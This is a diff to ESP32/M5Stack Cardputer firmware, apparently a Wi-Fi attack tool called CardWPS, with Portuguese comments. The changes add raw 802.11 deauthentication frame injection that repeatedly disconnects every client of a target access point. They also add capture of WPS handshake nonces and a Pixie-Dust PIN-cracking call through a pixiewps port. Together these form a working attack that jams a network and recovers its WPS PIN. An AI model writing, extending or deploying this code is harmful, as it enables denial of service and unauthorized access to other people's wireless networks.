@@ -1,5 +1,7 @@
 /**
- * CardWPS v2.0 - Pixie-Dust + NULL PIN Attack com captura real EAP
+ * 
+ * CaardWPS v2.0 - Pixie-Dust + NULL PIN Attack com captura real EAP
+ * 
  * M5Stack Cardputer - Modo promíscuo para sniffing de handshake WPS
  */
 
@@ -12,6 +14,7 @@
 #include <cstring>
 #include <esp_system.h>
 #include <mbedtls/sha256.h>
+#include "pixiewps_esp.h"
 
 // ============================================================================
 // Constantes
@@ -33,6 +36,12 @@
 #define WPS_MSG_M6          0x09
 #define WPS_MSG_M7          0x0A
 #define WPS_MSG_M8          0x0B
+
+// Deauth: forcamos clientes associados a reconectar para que o AP/enrollee
+// troque o handshake WPS (M1-M3) enquanto escutamos em modo promiscuo.
+#define DEAUTH_FRAME_LEN    26
+#define DEAUTH_BURST        8
+#define MAX_CLIENTS         16
 
 const uint64_t NULL_PINS[] = {
     0x00000000, 0x12345670, 0x00000001,
@@ -67,6 +76,11 @@ struct WPSHandshake {
     uint8_t r_s1_enc[16];
     uint8_t r_s2_enc[16];
     uint8_t auth_key[32];       // <-- CORRIGIDO: campo adicionado
+    uint8_t e_nonce[16];        // E-Nonce (M1)
+    uint8_t r_nonce[16];        // R-Nonce (M2)
+    uint8_t e_bssid[6];         // Enrollee BSSID (M1)
+    bool has_e_nonce;
+    bool has_r_nonce;
     bool has_m1;
     bool has_m2;
     bool has_m3;
@@ -403,16 +417,27 @@ static void processCapturedPacket(const CapturedPacket& pkt, WPSHandshake* hs) {
     const uint8_t* wpsData = payload + offset;
 
     switch (wpsOpCode) {
-        case WPS_MSG_M1:
+                case WPS_MSG_M1:
             if (extractWpsAttribute(wpsData, wpsDataLen, 0x1032, hs->pke, 192)) {
                 hs->has_m1 = true;
                 Serial.println("[SNIFF] M1: PKe extraido");
+            }
+            if (extractWpsAttribute(wpsData, wpsDataLen, 0x1026, hs->e_nonce, 16)) {
+                hs->has_e_nonce = true;
+                Serial.println("[SNIFF] M1: E-Nonce extraido");
+            }
+            if (extractWpsAttribute(wpsData, wpsDataLen, 0x1023, hs->e_bssid, 6)) {
+                Serial.println("[SNIFF] M1: BSSID extraido");
             }
             break;
         case WPS_MSG_M2:
             if (extractWpsAttribute(wpsData, wpsDataLen, 0x1032, hs->pkr, 192)) {
                 hs->has_m2 = true;
                 Serial.println("[SNIFF] M2: PKr extraido");
+            }
+            if (extractWpsAttribute(wpsData, wpsDataLen, 0x1027, hs->r_nonce, 16)) {
+                hs->has_r_nonce = true;
+                Serial.println("[SNIFF] M2: R-Nonce extraido");
             }
             break;
         case WPS_MSG_M3:
@@ -459,6 +484,43 @@ static void processCapturedPacket(const CapturedPacket& pkt, WPSHandshake* hs) {
     }
 }
 
+/* Envia um frame de deauth (802.11 management) para forcar clientes do AP
+ * a reconectarem, gerando o handshake WPS (M1-M3) que o sniffer captura.
+ * Suporta deauth broadcast (dst=FF:FF:...) e dirigido (dst=cliente). */
+static void sendDeauth(const uint8_t* bssid, const uint8_t* dst) {
+    uint8_t frame[DEAUTH_FRAME_LEN];
+    memset(frame, 0, sizeof(frame));
+
+    frame[0] = 0xC0;                 // frame control: management, deauth
+    frame[1] = 0x00;
+    frame[2] = 0x3A;                 // duration
+    frame[3] = 0x01;
+
+    memcpy(&frame[4],  dst,   6);    // addr1 = destino
+    memcpy(&frame[10], bssid, 6);    // addr2 = BSSID (fonte)
+    memcpy(&frame[16], bssid, 6);    // addr3 = BSSID
+    frame[22] = 0x01;                // reason code = 1 (unspecified)
+    frame[23] = 0x00;
+    frame[24] = 0x07;                // sequence control
+    frame[25] = 0x00;
+
+    esp_err_t err = esp_wifi_80211_tx(WIFI_IF_STA, frame, DEAUTH_FRAME_LEN, false);
+    if (err != ESP_OK) {
+        Serial.printf("[DEAUTH] tx falhou: %d\n", (int)err);
+    }
+}
+
+/* Deauth broadcast (FF) para o AP alvo: derruba todos os clientes associados
+ * de uma vez e os faz reconectar. */
+static void sendDeauthBroadcast(const uint8_t* bssid) {
+    static const uint8_t bcast[6] = {0xFF,0xFF,0xFF,0xFF,0xFF,0xFF};
+    for (int i = 0; i < DEAUTH_BURST; i++) {
+        sendDeauth(bssid, bcast);
+        delay(20);
+    }
+    Serial.println("[DEAUTH] Broadcast enviado");
+}
+
 static void startSniffer(uint8_t channel) {
     Serial.printf("[SNIFF] Iniciando no canal %d\n", channel);
 
@@ -477,9 +539,11 @@ static void startSniffer(uint8_t channel) {
     if (err != ESP_OK) Serial.printf("[SNIFF] set_promiscuous falhou: %d\n", (int)err);
     esp_wifi_set_promiscuous_rx_cb(&snifferCallback);
 
-    // CORRIGIDO: filter sem temporary
+        // Captura DATA (EAPOL/WPS) + MANAGEMENT (deauth/assoc), para enxergar
+    // a reconexao dos clientes apos o deauth.
     wifi_promiscuous_filter_t filter;
-    filter.filter_mask = WIFI_PROMIS_FILTER_MASK_DATA;
+    filter.filter_mask = WIFI_PROMIS_FILTER_MASK_DATA |
+                         WIFI_PROMIS_FILTER_MASK_MGMT;
     esp_wifi_set_promiscuous_filter(&filter);
 
     Serial.println("[SNIFF] Modo promiscuo ativado");
@@ -752,67 +816,45 @@ static void computeEHash2(const uint8_t* auth_key,
     hmacSha256(auth_key, 32, buf, sizeof(buf), e_hash2);
 }
 
-// Pixie-Dust: recupera PIN usando nonces previsíveis
+// Pixie-Dust: recupera PIN usando o algoritmo real do pixiewps
 static bool pixieDustRecoverPin(WPSHandshake* hs, uint64_t* recovered_pin) {
     if (!hs->valid) {
         Serial.println("[PIXIE] Handshake invalido, abortando");
         return false;
     }
-
-    uint32_t known_nonces[] = {
-        0x00000000, 0x00000001, 0xFFFFFFFF,
-        0xDEADBEEF, 0xCAFEBABE, 0xBAADF00D,
-        0xFEEDFACE, 0x0BADF00D, 0xDEADC0DE,
-        0x600DC0DE, 0x8BADF00D, 0xDEFEC8ED,
-        0xC001D00D, 0xCAFED00D, 0xDECAFBAD
-    };
-    int num_nonces = sizeof(known_nonces) / sizeof(known_nonces[0]);
-
-    Serial.println("[PIXIE] Iniciando recuperacao de PIN...");
-
-    for (int n1 = 0; n1 < num_nonces; n1++) {
-        for (int n2 = 0; n2 < num_nonces; n2++) {
-            uint8_t e_s1[16], e_s2[16];
-            memset(e_s1, 0, 16);
-            memset(e_s2, 0, 16);
-
-            e_s1[0] = (known_nonces[n1] >> 24) & 0xFF;
-            e_s1[1] = (known_nonces[n1] >> 16) & 0xFF;
-            e_s1[2] = (known_nonces[n1] >> 8) & 0xFF;
-            e_s1[3] = known_nonces[n1] & 0xFF;
-
-            e_s2[0] = (known_nonces[n2] >> 24) & 0xFF;
-            e_s2[1] = (known_nonces[n2] >> 16) & 0xFF;
-            e_s2[2] = (known_nonces[n2] >> 8) & 0xFF;
-            e_s2[3] = known_nonces[n2] & 0xFF;
-
-            for (uint32_t psk1 = 0; psk1 <= 9999; psk1++) {
-                uint8_t computed_hash1[32];
-                computeEHash1(hs->auth_key, e_s1, psk1, hs->pke, hs->pkr, computed_hash1);
-
-                if (memcmp(computed_hash1, hs->e_hash1, 32) == 0) {
-                    Serial.printf("[PIXIE] PSK1 encontrado: %04u\n", psk1);
-
-                    for (uint32_t psk2 = 0; psk2 <= 999; psk2++) {
-                        uint8_t computed_hash2[32];
-                        computeEHash2(hs->auth_key, e_s2, psk2, hs->pke, hs->pkr, computed_hash2);
-
-                        if (memcmp(computed_hash2, hs->e_hash2, 32) == 0) {
-                            Serial.printf("[PIXIE] PSK2 encontrado: %03u\n", psk2);
-
-                            uint32_t pin_numeric = psk1 * 10000 + psk2 * 10 + (psk2 % 10);
-                            *recovered_pin = pin_numeric;
-
-                            Serial.printf("[PIXIE] PIN recuperado: %08u\n", pin_numeric);
-                            return true;
-                        }
-                    }
-                }
-            }
-        }
+    if (!hs->has_e_nonce) {
+        Serial.println("[PIXIE] E-Nonce ausente no M1, abortando");
+        return false;
     }
 
-    Serial.println("[PIXIE] PIN nao recuperado com nonces conhecidos");
+    Serial.println("[PIXIE] Iniciando recuperacao de PIN (algoritmo pixiewps)...");
+
+    PwpInput in;
+    memset(&in, 0, sizeof(in));
+    in.pke = hs->pke;
+    in.pkr = hs->pkr;
+    in.e_hash1 = hs->e_hash1;
+    in.e_hash2 = hs->e_hash2;
+    in.e_nonce = hs->e_nonce;
+    in.r_nonce = hs->has_r_nonce ? hs->r_nonce : NULL;
+    in.e_bssid = hs->e_bssid;
+    // authkey: se o campo estiver preenchido, usa; senao deixa derivar
+    bool has_ak = false;
+    for (int i = 0; i < 32; i++) {
+        if (hs->auth_key[i] != 0) { has_ak = true; break; }
+    }
+        in.authkey = has_ak ? hs->auth_key : NULL;
+    // O modulo detecta chaves DH pequenas pelo formato do PKr
+    in.small_dh_keys = false;
+
+    PwpResult res;
+    if (pixiewps_crack(&in, &res) && res.found) {
+        Serial.printf("[PIXIE] Modo %d, PIN recuperado: %s\n", res.mode, res.pin);
+        *recovered_pin = strtoull(res.pin, NULL, 10);
+        return true;
+    }
+
+    Serial.println("[PIXIE] PIN nao recuperado");
     return false;
 }
 
@@ -888,14 +930,27 @@ static void attackWps(const WifiNetwork& target) {
         strcpy(wps_config.factory_info.model_number, "ESP32");
         strcpy(wps_config.factory_info.device_name, "ESP32 STATION");
 
-        esp_wifi_wps_enable(&wps_config);
+                esp_wifi_wps_enable(&wps_config);
         esp_wifi_wps_start(WPS_TIMEOUT_MS);
+
+        // DEAUTH: forca os clientes associados a reconectar. A reconexao
+        // passa pelo WPS/EAP e o sniffer captura o handshake M1-M3.
+        // Faz em surtos repetidos ao longo da janela de sniff.
+        sendDeauthBroadcast(g_targetBssid);
 
         // Aguarda handshake ou timeout (com tela atualizando: nao parece travado)
         unsigned long sniffStart = millis();
         unsigned long lastDraw = 0;
+        unsigned long lastDeauth = millis();
         while (millis() - sniffStart < WPS_TIMEOUT_MS && g_attacking) {
             M5Cardputer.update();
+
+            // Repete o deauth a cada ~4s para maximizar a chance de pegar
+            // uma reconexao completa (M1-M3) enquanto escutamos.
+            if (millis() - lastDeauth >= 4000) {
+                lastDeauth = millis();
+                sendDeauthBroadcast(g_targetBssid);
+            }
 
             if (millis() - lastDraw >= 500) {
                 lastDraw = millis();
